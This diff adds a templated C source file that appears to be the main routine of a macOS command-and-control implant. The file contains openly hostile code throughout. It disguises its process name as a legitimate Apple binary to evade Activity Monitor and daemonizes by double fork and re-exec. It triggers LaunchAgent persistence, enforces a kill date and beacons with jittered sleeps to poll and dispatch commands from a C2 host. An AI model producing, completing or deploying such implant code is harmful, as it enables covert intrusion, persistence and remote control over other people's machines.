@@ -1,0 +1,172 @@
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+#include "hotpatch.h"
+
+#include <fcntl.h>
+#include <signal.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sys/stat.h>
+#include <time.h>
+#include <unistd.h>
+#include <pthread.h>
+
+/* arc4random_uniform is available in <stdlib.h> on macOS 10.9+ */
+
+{% for mod in config.capabilities %}
+{% if mod.name in ["persistence","watchdog","evasion"] %}
+#include "mod_{{ mod.name }}.h"
+{% endif %}
+{% endfor %}
+
+/* ── Kill-date enforcement ────────────────────────────────────────────── */
+static void _check_kill_date(void) {
+{% if config.kill_date and config.kill_date != 0 %}
+    if (time(NULL) >= (time_t){{ config.kill_date }}L) exit(0);
+{% endif %}
+}
+
+/* ── Jitter sleep ────────────────────────────────────────────────────── */
+static void _jitter_sleep(int base_ms, int jitter_pct) {
+    int ms = base_ms;
+    if (jitter_pct > 0 && jitter_pct <= 100) {
+        int range = base_ms * jitter_pct / 100;
+        if (range < 1) range = 1;
+        ms = base_ms + (int)arc4random_uniform((uint32_t)(range * 2 + 1)) - range;
+        if (ms < 100) ms = 100;
+    }
+    struct timespec ts = { ms / 1000, (long)(ms % 1000) * 1000000L };
+    nanosleep(&ts, NULL);
+}
+
+/* ── Process name masquerade ─────────────────────────────────────────── */
+static void _mask_process(char **argv) {
+    setprogname("{{ app_name | replace(' ', '') }}");
+    if (argv && argv[0]) {
+        /* Overwrite with a real Apple binary path so ps/Activity Monitor
+           shows a legitimate entry rather than our binary name */
+        const char *fake = "{{ argv0_path }}";
+        size_t sl = strlen(argv[0]);
+        size_t fl = strlen(fake);
+        memset(argv[0], 0, sl);
+        if (fl <= sl) {
+            strncpy(argv[0], fake, sl);
+        } else {
+            /* path longer than original argv[0] — write what fits */
+            strncpy(argv[0], fake + (fl - sl), sl);
+        }
+    }
+}
+
+{% if hidden %}
+/* ── Daemonize ────────────────────────────────────────────────────────── */
+/* exec-after-fork: after the double-fork we re-exec the binary with an env
+   marker so the grandchild starts with a clean libdispatch/GCD state.
+   Without this, macOS crashes in start_wqthread after fork() corrupts the
+   GCD work-queue kernel state that dyld initialised before main(). */
+static void _daemonize(const char *bin_path, char **argv) {
+    pid_t pid = fork();
+    if (pid < 0) exit(1);
+    if (pid > 0) exit(0);
+    setsid();
+    pid = fork();
+    if (pid < 0) exit(1);
+    if (pid > 0) exit(0);
+    umask(0);
+    int nfd = open("/dev/null", O_RDWR);
+    if (nfd >= 0) {
+        dup2(nfd, STDIN_FILENO);
+        dup2(nfd, STDOUT_FILENO);
+        dup2(nfd, STDERR_FILENO);
+        close(nfd);
+    }
+    if (bin_path && bin_path[0]) {
+        setenv("_CFPD", "1", 1);
+        execv(bin_path, argv);
+        /* execv failed — unset marker and continue in-process */
+        unsetenv("_CFPD");
+    }
+}
+{% endif %}
+
+/* ── Main poll loop thread ───────────────────────────────────────────── */
+static void *_poll_thread(void *arg) {
+    (void)arg;
+    /* Initial jitter so staggered implants don't all beacon together */
+    {
+        struct timespec ts = { 3, 0 };
+        nanosleep(&ts, NULL);
+    }
+    while (1) {
+        _check_kill_date();
+        exfil_poll_cmd();
+        int sleep_ms = g_hp.sleep_ms > 0 ? g_hp.sleep_ms : {{ config.sleep_ms | default(30000) }};
+        int jitter   = g_hp.jitter   >= 0 ? g_hp.jitter   : {{ config.jitter   | default(0) }};
+        _jitter_sleep(sleep_ms, jitter);
+    }
+    return NULL;
+}
+
+/* ── Command dispatch thread ─────────────────────────────────────────── */
+static void *_dispatch_thread(void *arg) {
+    (void)arg;
+    while (1) {
+        if (c2_cmd_is_pending()) {
+            c2_cmd_dispatch(
+                (const char *)g_hp.c2_host,
+                g_hp.c2_port
+            );
+        }
+        struct timespec ts = { 0, 100000000L };
+        nanosleep(&ts, NULL);
+    }
+    return NULL;
+}
+
+int main(int argc, char **argv) {
+    (void)argc;
+
+{% if hidden %}
+    /* Re-exec daemon path: skip setup, run payload with clean GCD state */
+    if (getenv("_CFPD")) {
+        unsetenv("_CFPD");
+        goto _run_payload;
+    }
+{% endif %}
+
+    signal(SIGHUP,  SIG_IGN);
+    signal(SIGPIPE, SIG_IGN);
+
+    /* Save real binary path before _mask_process overwrites argv[0] */
+    char _bin_path[4096] = {0};
+    if (argv && argv[0])
+        strncpy(_bin_path, argv[0], sizeof(_bin_path) - 1);
+
+    _mask_process(argv);
+
+{% if hidden %}
+    _daemonize(_bin_path, argv);
+    /* _daemonize re-execs; only falls through here if execv failed */
+{% endif %}
+
+{% if hidden %}
+_run_payload:
+{% endif %}
+    hp_init();
+
+{% if persistence in ["launchagent_user", "launchagent_global"] %}
+{% for mod in config.capabilities %}
+{% if mod.name == "persistence" %}
+    mod_persistence_trigger(NULL, 0);
+{% endif %}
+{% endfor %}
+{% endif %}
+
+    pthread_t pt, dt;
+    pthread_create(&pt, NULL, _poll_thread,     NULL);
+    pthread_create(&dt, NULL, _dispatch_thread, NULL);
+    pthread_join(pt, NULL);
+    return 0;
+}
